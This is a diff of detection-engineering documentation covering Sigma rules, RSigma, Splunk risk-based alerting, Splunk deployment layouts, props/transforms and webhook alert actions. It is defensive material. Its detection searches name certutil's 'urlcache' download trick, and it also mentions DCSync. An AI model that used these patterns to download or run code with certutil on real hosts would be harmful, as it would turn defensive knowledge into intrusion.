@@ -218,9 +218,9 @@ The recordings hold only events that a published rule matched. A rule that finds
 
 Load events into the sample data panel to see which ones a rule matches. The panel takes JSON, NDJSON, JSONL and CSV, and detects the format from the content. Files with a UTF-16 byte order mark, which Windows PowerShell 5 writes with `Out-File`, are decoded correctly. EVTX files are refused with a message: convert them to JSON first with a tool such as EvtxECmd.
 
-Evaluation runs in the browser on rsigma, compiled to WebAssembly, and shows records, matches and the match rate. A regex box filters the raw lines. Check two limits before you trust a result.
+Evaluation runs in the browser on [RSigma](https://detection.studio/docs/rsigma), compiled to WebAssembly, and shows records, matches and the match rate. A regex box filters the raw lines. Check two limits before you trust a result.
 
-- rsigma supports fewer pipeline features than pySigma. Pipelines it can't run are listed under "Pipelines not supported for sample data". They still apply to the converted query.
+- RSigma supports fewer pipeline features than pySigma. Pipelines it can't run are listed under "Pipelines not supported for sample data". They still apply to the converted query.
 - A correlation rule counts events in a sliding window and reads their time from `@timestamp`, `timestamp`, `EventTime`, `TimeCreated` or `eventTime`. Splunk and ES|QL count in fixed buckets, so a burst that alerts here can split across two of theirs.
 
 When a rule carries a SigmaHQ `regression_tests_path`, the Studio fetches that rule's regression events from the SigmaHQ repository and compares the match count with the expected one.
@@ -1759,7 +1759,7 @@ Each state needs its own test event, because each one changes the result of a di
 
 ## References
 
-- [Splunk: Difference between NOT and !=](https://docs.splunk.com/Documentation/Splunk/latest/Search/NOTexpressions)
+- [Splunk: Difference between NOT and !=](https://help.splunk.com/en/splunk-enterprise/search/search-manual/9.4/expressions-and-predicates/difference-between-and-not)
 - [Elastic: Working with NULL values in ES|QL](https://www.elastic.co/docs/reference/query-languages/esql/esql-null-values)
 - [Elastic: ES|QL unmapped fields](https://www.elastic.co/docs/reference/query-languages/esql/esql-unmapped-fields)
 - [Microsoft: column_ifexists()](https://learn.microsoft.com/en-us/kusto/query/column-ifexists-function)
@@ -3248,9 +3248,42 @@ filter:
 > [!FIELD] Splunk Threat Research, 2023
 > ESCU's [Windows Common Abused Cmd Shell Risk Behavior](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_common_abused_cmd_shell_risk_behavior.yml) fires on four or more distinct rules per host and notes production may need more.
 
-Sigma has no standard field for the matched rule. Splunk output sets `event_type` to the rule name, so `dc(event_type)` works, and [risk-based alerting](https://detection.studio/docs/splunk#risk-based-alerting) does the same job. ES|QL joins the base rules with `or` and sets no such field, so on Elastic emit each base rule as a building block rule (`generate: true`) and count distinct `kibana.alert.rule.name` per `host.name` in `.alerts-security.alerts-*`.
+Sigma has no standard field for the matched rule. Splunk output sets `event_type` to the rule name, so `dc(event_type)` works, and [risk-based alerting](#risk-based-alerting) does the same job. ES|QL joins the base rules with `or` and sets no such field, so on Elastic emit each base rule as a building block rule (`generate: true`) and count distinct `kibana.alert.rule.name` per `host.name` in `.alerts-security.alerts-*`.
 
 Take the window from the attacker's tempo ([machine-speed sessions](https://detection.studio/docs/deeper/machine-speed)). For the threshold, run the correlation with `gte: 1` for a month and alert one above the busiest legitimate host. Splunk and ES|QL count in fixed buckets. A burst from 10:28 to 10:33 splits in two unless a second correlation uses a 2-hour window.
+
+## Risk-based alerting
+
+[Risk-based alerting](https://github.com/splunk/rba) (RBA) is a feature of Splunk Enterprise Security, a separate product from Splunk Enterprise. Behaviour rules write scored risk events against a host or user, and a risk incident rule fires when one object collects enough risk or enough distinct rules in a window. Enterprise Security 8 calls risk events [intermediate findings](https://help.splunk.com/en/splunk-enterprise-security-8/administer/8.0/findings) and notables findings.
+
+Map Sigma's `level` to a score. Splunk's [contentctl](https://github.com/splunk/contentctl) derives severity from a score with these bands, so read them in reverse.
+
+| Sigma `level` | Risk score | Treatment |
+|---|---|---|
+| `informational` | 0 to 20 | Risk only, often skipped |
+| `low` | 21 to 40 | Risk only |
+| `medium` | 41 to 60 | Risk only, the bulk of behaviour rules |
+| `high` | 61 to 80 | Risk, and a finding if it fires alone |
+| `critical` | 81 to 100 | Finding immediately |
+
+Add the risk action as per-rule keys in the Splunk guide's [`splunk.yml`](https://detection.studio/docs/splunk#merge-settings-in-ci). This stanza is hand-written in the shape contentctl generates for ESCU detections.
+
+```ini [savedsearches.conf (hand-written)]
+[Certutil download]
+action.risk = 1
+action.risk.param._risk_message = certutil downloaded a file on $dest$ as $user$
+action.risk.param._risk = [{"risk_object_field": "dest", "risk_object_type": "system", "risk_score": 50}, {"risk_object_field": "user", "risk_object_type": "user", "risk_score": 50}, {"threat_object_field": "process", "threat_object_type": "process"}]
+```
+
+One rule firing a hundred times can still cross the threshold alone. Adopt the RBA community's [score stacking limit](https://github.com/splunk/rba/blob/main/docs/searches/limit_score_stacking.md), or count distinct rules instead of summing scores.
+
+<RiskExplorer />
+
+> [!TIP] Stop the sliding-window repeats
+> A rolling window fires the same host again as risk events arrive and age out. The RBA community's [deduplication method](https://github.com/splunk/rba/blob/main/docs/searches/deduplicate_notables.md) records `alert=yes` or `alert=no` per entity in a lookup and lets a finding through only when something about that entity changed.
+
+> [!TIP] Score threat objects by rarity
+> A command line seen on one laptop deserves more points than one seen on 400 servers. The [threat object prevalence](https://github.com/splunk/rba/blob/main/docs/searches/threat_object_prevalence.md) search runs `| from datamodel Risk.All_Risk` over at least 7 days and counts users, hosts and rules per threat object, so the incident rule can weight rare objects up.
 
 ## Backend support
 
@@ -3278,6 +3311,11 @@ The [Studio](https://detection.studio/docs/studio#sample-data-and-evaluation) co
 - [Sigma correlation rules specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md)
 - [Sysdig: AI agent at the wheel](https://www.sysdig.com/blog/ai-agent-at-the-wheel-how-an-attacker-used-llms-to-move-from-a-cve-to-an-internal-database-in-4-pivots)
 - [Elastic: About building block rules](https://www.elastic.co/guide/en/security/current/building-block-rule.html)
+- [Splunk ES 8: Findings and intermediate findings](https://help.splunk.com/en/splunk-enterprise-security-8/administer/8.0/findings)
+- [Splunk RBA community repository](https://github.com/splunk/rba)
+- [Splunk RBA community: Limit score stacking](https://github.com/splunk/rba/blob/main/docs/searches/limit_score_stacking.md)
+- [Splunk RBA community: Deduplicate notable events](https://github.com/splunk/rba/blob/main/docs/searches/deduplicate_notables.md)
+- [Splunk RBA community: Threat object prevalence](https://github.com/splunk/rba/blob/main/docs/searches/threat_object_prevalence.md)
 - [Splunk ESCU: Windows Common Abused Cmd Shell Risk Behavior](https://github.com/splunk/security_content/blob/develop/detections/endpoint/windows_common_abused_cmd_shell_risk_behavior.yml)
 
 
@@ -3534,7 +3572,7 @@ On Elastic, an EQL rule can also fire when an expected event does not arrive, as
 
 ## References
 
-- [Splunk: Time modifiers (_index_earliest)](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/SearchTimeModifiers)
+- [Splunk: Time modifiers (_index_earliest)](https://help.splunk.com/en/splunk-enterprise/search/spl-search-reference/9.4/time-format-variables-and-modifiers/time-modifiers)
 - [Elastic: Common rule settings](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/common-rule-settings.md)
 - [Elastic: Troubleshoot ingestion pipeline delay](https://github.com/elastic/docs-content/blob/main/troubleshoot/security/detection-rules.md)
 - [elastic/detection-rules](https://github.com/elastic/detection-rules)
@@ -4393,7 +4431,7 @@ A rule names a field, and the query runs whether or not the index holds that fie
 
 ## Mapping fields
 
-The same field goes by a different name in every schema. [Splunk's CIM](https://docs.splunk.com/Documentation/CIM/latest/User/Endpoint) calls `Image` `process_path`, and [Elastic's ECS](https://www.elastic.co/docs/reference/ecs/ecs-process) calls it `process.executable`. A pipeline renames fields, adds conditions and wraps the finished query during conversion, so the rule does not need to know. Below, one rule gets a pipeline per SIEM, with CIM names and the `endpoint` index for Splunk and ECS names and the Sysmon data stream for Elasticsearch. The [Sigma docs](https://sigmahq.io/docs/digging-deeper/pipelines.html) list every step type.
+The same field goes by a different name in every schema. [Splunk's CIM](https://help.splunk.com/en/data-management/common-information-model/8.9/data-models/endpoint) calls `Image` `process_path`, and [Elastic's ECS](https://www.elastic.co/docs/reference/ecs/ecs-process) calls it `process.executable`. A pipeline renames fields, adds conditions and wraps the finished query during conversion, so the rule does not need to know. Below, one rule gets a pipeline per SIEM, with CIM names and the `endpoint` index for Splunk and ECS names and the Sysmon data stream for Elasticsearch. The [Sigma docs](https://sigmahq.io/docs/digging-deeper/pipelines.html) list every step type.
 
 <Flow title="Image renamed by one pipeline per SIEM" :steps="[
   { label: 'Sigma rule', kind: 'file', sub: 'Image|endswith', icon: 'rule' },
@@ -4849,8 +4887,8 @@ sigma convert -t esql -p ecs_windows -p pipelines/elastic.yml -f siem_rule_ndjso
 - [pySigma: Query templates](https://github.com/SigmaHQ/pySigma/blob/main/sigma/processing/postprocessing.py)
 - [Sigma taxonomy appendix](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-appendix-taxonomy.md)
 - [Elasticsearch: Field capabilities API](https://www.elastic.co/docs/api/doc/elasticsearch/operation/operation-field-caps)
-- [Splunk: fieldsummary](https://docs.splunk.com/Documentation/Splunk/latest/SearchReference/Fieldsummary)
-- [Splunk CIM: Endpoint data model](https://docs.splunk.com/Documentation/CIM/latest/User/Endpoint)
+- [Splunk: fieldsummary](https://help.splunk.com/en/splunk-enterprise/search/spl-search-reference/9.4/search-commands/fieldsummary)
+- [Splunk CIM: Endpoint data model](https://help.splunk.com/en/data-management/common-information-model/8.9/data-models/endpoint)
 - [Elastic Common Schema: Process fields](https://www.elastic.co/docs/reference/ecs/ecs-process)
 - [sysmon-modular](https://github.com/olafhartong/sysmon-modular)
 - [SigmaHQ on Medium: Connecting Sigma rule sets to your environment with processing pipelines](https://medium.com/sigma-hq/connecting-sigma-rule-sets-to-your-environment-with-processing-pipelines-4ee1bd577070)
@@ -6086,13 +6124,13 @@ High-impact detections don't fit an average. A rule for [DCSync](https://detecti
 
 # Detection architectures
 
-> Compare search-driven, schema-driven, endpoint-native, metric-driven and data lake platforms by where fields resolve, how rules run and how a converted rule fails.
+> Compare search-driven, schema-driven, endpoint-native, metric-driven, data lake and stream-driven platforms by where fields resolve, how rules run and how a converted rule fails.
 
 Source: https://detection.studio/docs/platforms
 
 Each platform resolves field names at a different stage and runs the query on a different scheduler. Those two choices decide whether a broken rule fails at conversion or deploys and returns nothing.
 
-## Five architectures
+## Six architectures
 
 | Architecture | Platforms | Fields resolve at | A wrong field name |
 | --- | --- | --- | --- |
@@ -6101,6 +6139,7 @@ Each platform resolves field names at a different stage and runs the query on a 
 | Endpoint-native | [Defender](https://detection.studio/docs/defender), [CrowdStrike](https://detection.studio/docs/crowdstrike), [SentinelOne](https://detection.studio/docs/sentinelone) | The vendor's own event model | Refused, dropped or widened, by vendor |
 | Metric-driven | [Loki](https://detection.studio/docs/loki) ruler, Grafana alerting | Query time, then counted | Counts zero, which looks healthy |
 | Data lake | [Athena, Databricks, ClickHouse](https://detection.studio/docs/datalake), [SQLite](https://detection.studio/docs/sqlite) | The table you point the query at | Query error, or no rows |
+| Stream-driven | [RSigma](https://detection.studio/docs/rsigma) | The event as it arrives | Runs and matches nothing |
 
 <Flow title="Stage where each architecture resolves fields" :steps="[
   { label: 'Sensor', kind: 'service', sub: 'endpoint-native, the vendor event model', icon: 'defender', etl: ['extract'] },
@@ -6153,6 +6192,10 @@ Correlation rules convert to a metric query whose `group-by` becomes the `by` cl
 Athena, Databricks and ClickHouse hold a year or more of logs as Parquet or Delta tables and bill by the byte scanned. None of them raises alerts the way a SIEM does. Keep alerting in the SIEM. Use the lake to [retro-hunt](https://detection.studio/docs/datalake#retro-hunting-with-the-converted-predicate) a new rule over last spring's logs.
 
 The three SQL dialects treat case differently, and a plain equality on ClickHouse doesn't ignore case. A lake detection needs a scheduler around it, such as the Databricks `lakewatch` or ClickHouse `clickdetect` output formats, or EventBridge Scheduler for Athena. Objects reach S3 in batches, so the query needs a look-back longer than its interval. [SQLite](https://detection.studio/docs/sqlite) covers the first day of an incident, with a zip of exported logs and no SIEM.
+
+### Stream-driven
+
+[RSigma](https://detection.studio/docs/rsigma) holds the Sigma rules in memory and tests each event before it is stored, so there is no converted query, schedule or look-back. It can't search last week either, so the logs still need a home. By default it ignores `logsource`, and Windows rules fire on Linux events until you turn routing on.
 
 Enforcement points such as [Cloudflare WAF](https://detection.studio/docs/edge/cloudflare) evaluate the same rule on each request, then block, challenge or log it.
 
@@ -6460,20 +6503,135 @@ Use Sigma for the detections you keep, and skip it for one-off queries. A 2 a.m.
 
 # Splunk
 
-> Map your sourcetypes, pick the pipeline, search data models with tstats, schedule by index time, ship savedsearches.conf and tune with risk scores and Sigma filters.
+> Map your sourcetypes, pick the pipeline, search data models with tstats, schedule by index time, ship savedsearches.conf with alert actions and tune with Sigma filters.
 
 Source: https://detection.studio/docs/splunk
 
-A converted rule can run in Splunk every 15 minutes and return nothing because it searches the wrong index, spells a field in the wrong case or skips late events. Splunk reports no error for any of them. The sections below follow one certutil rule from the forwarders to a risk-scored alert.
+A converted rule can run in Splunk every 15 minutes and return nothing because it searches the wrong index, spells a field in the wrong case or skips late events. Splunk reports no error for any of them. The sections below follow one certutil rule from the forwarders to a webhook.
 
 > [!TIP] Page summary
+> - Check the seven [alerting requirements](#alerting-setup) before blaming a rule.
 > - Run `| tstats count where index=* by index, source, sourcetype` to see how Windows and Sysmon data arrive.
 > - Convert process rules with `-p splunk_cim -f data_model` and keep Sysmon-only rules as raw searches.
 > - Start every search with a per-category macro such as `` `sigma_process_creation` `` that holds the index and sourcetype.
 > - Schedule with `dispatch.index_earliest` and a wide `dispatch.earliest_time`, after measuring lag.
 > - Ship `savedsearches.conf` from a CI merge step that adds the schedule and throttles on `dest,user`.
-> - Score behaviour rules into the risk index from their Sigma `level` and page on the risk incident rule.
+> - Send each result to a webhook with an alert action.
 > - Keep scanners and jump hosts in lookups and per-rule exceptions in [Sigma filters](https://detection.studio/docs/filtering).
+
+## Splunk architecture
+
+Forwarders collect and send events. The Universal Forwarder [can't search or alert](https://help.splunk.com/en/data-management/onboard-data-to-splunk-enterprise/forwarding-and-receiving-data/9.4/introduction-to-forwarding/types-of-forwarders), so detections don't run on the host. A Splunk detection is a saved search that the search head runs on a schedule against the indexers, and an [alert action](#alert-actions) passes its results on.
+
+<Flow title="From a host to an alert" mode="push" :steps="[
+  { label: 'Universal Forwarder', kind: 'service', sub: 'collects, no detection', etl: ['extract', 'buffer'], group: 'Host', icon: 'splunk' },
+  { label: 'Heavy Forwarder', kind: 'service', sub: 'optional, parses events', via: 'TCP 9997', etl: ['transform'], group: 'Splunk', icon: 'splunk' },
+  { label: 'Indexer', kind: 'store', sub: 'parses and stores', via: 'TCP 9997', etl: ['transform', 'load'], group: 'Splunk', icon: 'splunk' },
+  { label: 'Search head', kind: 'service', sub: 'scheduled searches', via: 'searches', accent: true, group: 'Splunk', icon: 'splunk' },
+  { label: 'Alert action', kind: 'action', sub: 'webhook, email', via: 'results' },
+]" />
+
+| Server | Job | Configuration |
+|---|---|---|
+| Universal Forwarder | Reads event logs and files and sends them on | `inputs.conf` and `outputs.conf` ([Windows setup](https://detection.studio/docs/sources/windows#splunk-universal-forwarder)) |
+| Heavy Forwarder (optional) | Drops, masks or routes events before they reach the indexers, and runs add-ons that poll cloud APIs | `inputs.conf`, `props.conf`, `transforms.conf` |
+| Indexer | Parses events that arrive unparsed, then stores them | `indexes.conf`, `props.conf`, `transforms.conf` |
+| Search head | Extracts fields, runs scheduled searches and their actions | `props.conf`, `macros.conf`, `savedsearches.conf` |
+
+In a small deployment one server is both indexer and search head. The searches here run on Splunk Enterprise without <Term note="Splunk Enterprise Security is a separate, paid product that runs on top of Splunk. It adds a triage queue and risk scoring. This guide doesn't cover it.">Splunk Enterprise Security</Term>.
+
+## Common layouts
+
+Splunk publishes [validated architectures](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/topology-selection-guidance) with a code for each layout. The letter describes the indexers and the number describes the search heads.
+
+| Code | Layout | Choose it when |
+|---|---|---|
+| [S1](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/single-server-deployment-s1) | One server indexes and searches | You ingest under about 300 GB a day and can be without Splunk for a while |
+| [D1](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/distributed-non-clustered-deployment-d1--d11) | Two or more separate indexers, one search head | Ingest is larger, and searches may miss an indexer's data while it is down |
+| [C1](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/distributed-clustered-deployment---single-site-c1--c11) | An indexer cluster that keeps copies, one search head | Every event has to stay searchable when an indexer fails |
+| [C3](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/distributed-clustered-deployment-with-shc---single-site-c3--c13) | An indexer cluster and at least three clustered search heads | Alerts have to keep running when a search head fails, or you run more than about 50 searches at once |
+| [M2 to M4](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/splunk-platform-indexing-and-search/distributed-clustered-deployment---multisite-m2--m12) | Clusters across two or more sites | Alerting has to survive the loss of a data centre |
+
+Splunk's questionnaire sends threat detection to a clustered indexer tier, as a gap in search results is a missed alert. C1 still has a single search head, and alerting stops with it. Use C3 when somebody is paged from Splunk, and S1 for a lab or a small team.
+
+### Layouts to avoid
+
+These are common, and Splunk's own guidance warns about each of them.
+
+| Layout | Effect on detections | Replacement |
+|---|---|---|
+| Firewalls sending syslog straight to a Splunk TCP or UDP port | Events sent during a restart are lost. Splunk [strongly discourages it](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/getting-data-in-forwarding-and-preprocessing/syslog-data-collection) | A syslog server writing files for a Universal Forwarder, or Splunk Connect for Syslog |
+| Hundreds of forwarders behind one or two heavy forwarders | A few indexers get most of the data and events queue up, so searches slow down and [lag](#measure-lag) grows | Direct forwarding, or a tier sized with the [intermediate routing guide](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/getting-data-in-forwarding-and-preprocessing/intermediate-data-routing-using-universal-and-heavy-forwarders) |
+| An active and a standby forwarder that both hold the same syslog | A failover can index events twice, which inflates every count-based rule | Several active syslog servers behind a load balancer |
+
+### Splunk on Kubernetes
+
+The [Splunk Operator for Kubernetes](https://github.com/splunk/splunk-operator) deploys S1, C1, C3 and the multisite layouts from custom resources, and Splunk supports it in production. Its [validated architecture](https://help.splunk.com/en/splunk-enterprise/get-started/splunk-validated-architectures/applied-svas/splunk-operator-for-kubernetes) lists the limits. Production needs SmartStore, which keeps indexed data in object storage. D1 isn't recommended, the hardware needs match those of virtual machines, and Universal Forwarders are deployed outside the operator.
+
+## Alerting setup
+
+A converted rule alerts only when all seven of these are in place. Splunk stays quiet about most of the failures, so check them in this order.
+
+| Requirement | Where it is set | Check |
+|---|---|---|
+| Events reach an index | `inputs.conf`, `outputs.conf` | `\| tstats count where index=* by index, source, sourcetype` lists the source |
+| Events have the right time and boundaries | [`props.conf`](#props-and-transforms), index time | [Lag by sourcetype](#measure-lag) shows no negative or hour-sized values |
+| Fields have the names the rule uses | `props.conf` on the search head, or a Sigma [pipeline](#pick-the-pipeline) | `\| fieldsummary` over a day of the source lists `Image` or `EventCode` |
+| The search's owner may read the index and schedule searches | `srchIndexesAllowed` and the `schedule_search` capability in [`authorize.conf`](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/authorize.conf.spec) | Run the search logged in as that owner |
+| The search is scheduled over a window wider than the lag | [`savedsearches.conf`](#merge-settings-in-ci) | `enableSched = 1`, a `cron_schedule` and a trigger condition |
+| An action is attached | [`action.webhook = 1`](#alert-actions) or another action | Trigger the rule with a test event and look for it in the receiving tool |
+| The scheduler ran the search | Search head capacity | The [scheduler log](https://detection.studio/docs/detection-as-code/deployment#rule-executed) shows no `skipped` runs |
+
+## Props and transforms
+
+`props.conf` says how to treat a sourcetype, and `transforms.conf` holds the longer rules that it refers to. Both contain settings for two different moments, which decides the server a stanza has to be on.
+
+| Time | Applied by | Settings | Takes effect on |
+|---|---|---|---|
+| Index time | The first heavy forwarder or indexer that receives the event | `LINE_BREAKER`, `SHOULD_LINEMERGE`, `TIME_PREFIX`, `TIME_FORMAT`, `TZ`, `TRUNCATE`, `TRANSFORMS-` | New events only |
+| Search time | The search head | `EXTRACT-`, `REPORT-`, `KV_MODE`, `FIELDALIAS-`, `EVAL-`, `LOOKUP-` | Every search, old events included |
+
+Here is a sourcetype for a VPN gateway that logs one line per event. The first stanza sets line and time parsing instead of leaving Splunk to guess, and the transform drops debug lines before they count against the licence.
+
+```ini [Hand-written: props.conf on the heavy forwarder or indexer]
+[contoso:vpn]
+SHOULD_LINEMERGE = false
+LINE_BREAKER = ([\r\n]+)
+TIME_PREFIX = ^
+TIME_FORMAT = %Y-%m-%dT%H:%M:%S.%3N%z
+MAX_TIMESTAMP_LOOKAHEAD = 30
+TRUNCATE = 20000
+TRANSFORMS-drop = contoso_vpn_drop_debug
+```
+
+```ini [Hand-written: transforms.conf beside it]
+[contoso_vpn_drop_debug]
+REGEX = \blevel=debug\b
+DEST_KEY = queue
+FORMAT = nullQueue
+```
+
+On the search head, aliases give the fields the names your Sigma rules use. `ASNEW` leaves a field alone when the event already has one by that name.
+
+```ini [Hand-written: props.conf on the search head]
+[contoso:vpn]
+FIELDALIAS-sigma = user ASNEW User src_ip ASNEW SourceIp
+
+[XmlWinEventLog]
+FIELDALIAS-sigma = EventCode ASNEW EventID
+```
+
+Write stanzas like these only for in-house logs, as Splunkbase add-ons already parse and name the fields of common sources. Your changes to an add-on belong in its `local/` folder, because an upgrade replaces `default/`.
+
+When a setting has no effect, `splunk btool props list contoso:vpn --debug` prints the merged stanza with the file that each line came from, which shows whether another app overrides yours or the stanza is on the wrong server.
+
+| Task | Guide |
+|---|---|
+| Find the server a setting belongs on | [Configuration parameters and the data pipeline](https://help.splunk.com/en/data-management/splunk-enterprise-admin-manual/9.4/administer-splunk-enterprise-with-configuration-files/configuration-parameters-and-the-data-pipeline) |
+| Set up a new sourcetype, with a worked example | [Splunk Lantern: Configuring new source types](https://lantern.splunk.com/Splunk_Platform/Product_Tips/Data_Management/Configuring_new_source_types) |
+| Drop or route events with `transforms.conf` | [Route and filter data](https://help.splunk.com/en/data-management/onboard-data-to-splunk-enterprise/forwarding-and-receiving-data/9.4/perform-advanced-configuration/route-and-filter-data) |
+| Work out why an alias or lookup sees no value | [The sequence of search-time operations](https://help.splunk.com/en/splunk-enterprise/manage-knowledge-objects/knowledge-management-manual/9.4/get-started-with-knowledge-objects/the-sequence-of-search-time-operations) |
+| Look up a setting | The [`props.conf`](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/props.conf.spec) and [`transforms.conf`](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/transforms.conf.spec) specifications |
 
 ## Windows data in Splunk
 
@@ -6527,13 +6685,13 @@ detection:
 | none | nothing | You alias fields yourself in `props.conf`. |
 | `sysmon` | `EventID=1` | Sysmon via the [Splunk Add-on for Sysmon](https://splunkbase.splunk.com/app/5709). |
 | `windows-audit` | `EventID=4688`, `Image` becomes `NewProcessName` | Security 4688 only. No `OriginalFileName` exists there, so that branch can't match. |
-| `splunk_cim` | `Processes.*` data model fields | You search accelerated [CIM](https://docs.splunk.com/Documentation/CIM/latest/User/Endpoint) (Common Information Model) data with `tstats`. |
+| `splunk_cim` | `Processes.*` data model fields | You search accelerated [CIM](https://help.splunk.com/en/data-management/common-information-model/8.9/data-models/endpoint) (Common Information Model) data with `tstats`. |
 
 Use `sysmon` for raw searches and `splunk_cim` for anything that runs often, as the data model also covers every EDR (endpoint detection and response) product that feeds it. The [pipelines page](https://detection.studio/docs/data-quality/field-mapping) explains how to stack your own pipeline on top of these.
 
 ## Data models and tstats
 
-CIM add-ons map Sysmon's `Image` and your EDR's path field onto `Processes.process_path`, and `tstats` searches the [accelerated](https://docs.splunk.com/Documentation/Splunk/latest/Knowledge/Acceleratedatamodels) summaries instead of raw events. The live editor shows the default format, so this is `sigma convert -t splunk -p splunk_cim -f data_model` for a certutil rule, with line breaks added.
+CIM add-ons map Sysmon's `Image` and your EDR's path field onto `Processes.process_path`, and `tstats` searches the [accelerated](https://help.splunk.com/en/splunk-enterprise/manage-knowledge-objects/knowledge-management-manual/9.4/use-data-summaries-to-accelerate-searches/accelerate-data-models) summaries instead of raw events. The live editor shows the default format, so this is `sigma convert -t splunk -p splunk_cim -f data_model` for a certutil rule, with line breaks added.
 
 ```spl [sigma-cli output, data_model format]
 | tstats summariesonly=false allow_old_summaries=true fillnull_value="null"
@@ -6717,11 +6875,11 @@ description = Certutil fetching a file from a URL.
 search = Image="*\\certutil.exe" CommandLine="*urlcache*"
 ```
 
-The 30-day `[default]` window only suits a backfill. `-O min_time=-20m -O max_time=-5m` changes it, but the command line can't set a cron schedule, throttling or a risk action. A postprocessing template in this format receives the whole stanza, so the macro and index-time templates above write their text on a line above it.
+The 30-day `[default]` window only suits a backfill. `-O min_time=-20m -O max_time=-5m` changes it, but the command line can't set a cron schedule, throttling or an alert action. A postprocessing template in this format receives the whole stanza, so the macro and index-time templates above write their text on a line above it.
 
 ## Merge settings in CI
 
-Build the file in a short Python step instead. It converts each rule with the default format, where the macro pipeline (saved as `macro.yml`) works, and merges in settings from a `splunk.yml` next to the rules. Defaults apply to every rule, and a rule's ID overrides any of them. The index-time window moves into `dispatch.index_earliest` and `dispatch.index_latest`, which [`savedsearches.conf`](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/8.2/savedsearches.conf.spec) accepts for this purpose.
+Build the file in a short Python step instead. It converts each rule with the default format, where the macro pipeline (saved as `macro.yml`) works, and merges in settings from a `splunk.yml` next to the rules. Defaults apply to every rule, and a rule's ID overrides any of them. The index-time window moves into `dispatch.index_earliest` and `dispatch.index_latest`, which [`savedsearches.conf`](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/savedsearches.conf.spec) accepts for this purpose.
 
 ```yaml [splunk.yml]
 default:
@@ -6734,6 +6892,8 @@ default:
   alert.suppress: 1
   alert.suppress.period: 1h
   alert.suppress.fields: dest,user
+  action.webhook: 1
+  action.webhook.param.url: https://hooks.example.com/splunk
 0b7c9d4e-2f1a-4c3b-8e5d-6a7f8b9c0d1e:  # Certutil download
   alert.suppress.period: 4h
 ```
@@ -6790,52 +6950,40 @@ alert.digest_mode = 0
 alert.suppress = 1
 alert.suppress.period = 4h
 alert.suppress.fields = dest,user
+action.webhook = 1
+action.webhook.param.url = https://hooks.example.com/splunk
 ```
 
 Run the script in the same job as the [CI](https://detection.studio/docs/detection-as-code/deployment) conversion check, so a rule that stops converting fails the job and doesn't reach the app. Splunk merges stanzas that share a name, so fail the job when two rules share a title too.
 
 > [!TIP] Spread the quarter-hour pile-up
-> Rules on `*/15 * * * *` all start at :00, :15, :30 and :45, and the scheduler skips whatever it can't fit. Add `allow_skew: 5m` to the `default` block, and keep the plain cron. With a hand-staggered one such as `3-59/15`, the [spec](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/8.2/savedsearches.conf.spec) only lets the skew move the second a search starts. Each search's skew stays constant between runs, so its 15-minute index-time windows still line up end to end. Splunk's [schedule windows vs. skewing](https://www.splunk.com/en_us/blog/platform/schedule-windows-vs-skewing.html) post prefers `schedule_window` for searches that can start late.
+> Rules on `*/15 * * * *` all start at :00, :15, :30 and :45, and the scheduler skips whatever it can't fit. Add `allow_skew: 5m` to the `default` block, and keep the plain cron. With a hand-staggered one such as `3-59/15`, the [spec](https://github.com/splunk/vscode-extension-splunk/blob/master/spec_files/9.4/savedsearches.conf.spec) only lets the skew move the second a search starts. Each search's skew stays constant between runs, so its 15-minute index-time windows still line up end to end. Splunk's [schedule windows vs. skewing](https://www.splunk.com/en_us/blog/platform/schedule-windows-vs-skewing.html) post prefers `schedule_window` for searches that can start late.
 
 ## Throttle per host
 
-The `alert.suppress` defaults in `splunk.yml` raise one alert per `dest` and `user` pair, then hold that pair for an hour. Per-result throttling needs `alert.digest_mode = 0`, as digest mode treats each run as one alert. An empty `alert.suppress.fields` throttles the whole search, so during an outbreak the first host to match silences every other. With [risk-based alerting](#risk-based-alerting), throttle the risk incident rule and leave the rules that feed it alone.
+The `alert.suppress` defaults in `splunk.yml` raise one alert per `dest` and `user` pair, then hold that pair for an hour. Per-result throttling needs `alert.digest_mode = 0`, as digest mode treats each run as one alert. An empty `alert.suppress.fields` throttles the whole search, so during an outbreak the first host to match silences every other.
 
-## Risk-based alerting
+## Alert actions
 
-In [risk-based alerting](https://github.com/splunk/rba) (RBA), behaviour rules write scored risk events against a host or user, and a risk incident rule fires when one object collects enough risk or enough distinct rules in a window. Enterprise Security 8 calls risk events [intermediate findings](https://help.splunk.com/en/splunk-enterprise-security-8/administer/8.0/findings) and notables findings. [Weak signals](https://detection.studio/docs/correlation#chaining-weak-signals) covers the method.
+An alert action is what a triggered search does next. It is set on the saved search as `action.<name> = 1` plus its parameters, so the `splunk.yml` defaults above send every rule to one webhook.
 
-Map Sigma's `level` to a score. Splunk's [contentctl](https://github.com/splunk/contentctl) derives severity from a score with these bands, so read them in reverse.
+| Action | Use |
+|---|---|
+| `webhook` | Posts JSON to a case system, chat or automation tool |
+| `email` | Sends the result with a link to the search, for a small team without a case system |
+| `summary_index` | Writes results to another index, so a second search can [combine weak signals](https://detection.studio/docs/correlation#chaining-weak-signals) |
+| `lookup` | Appends results to a lookup file, such as a list of hosts already seen |
+| Add-on actions | Jira, ServiceNow and PagerDuty publish theirs on Splunkbase |
 
-| Sigma `level` | Risk score | Treatment |
-|---|---|---|
-| `informational` | 0 to 20 | Risk only, often skipped |
-| `low` | 21 to 40 | Risk only |
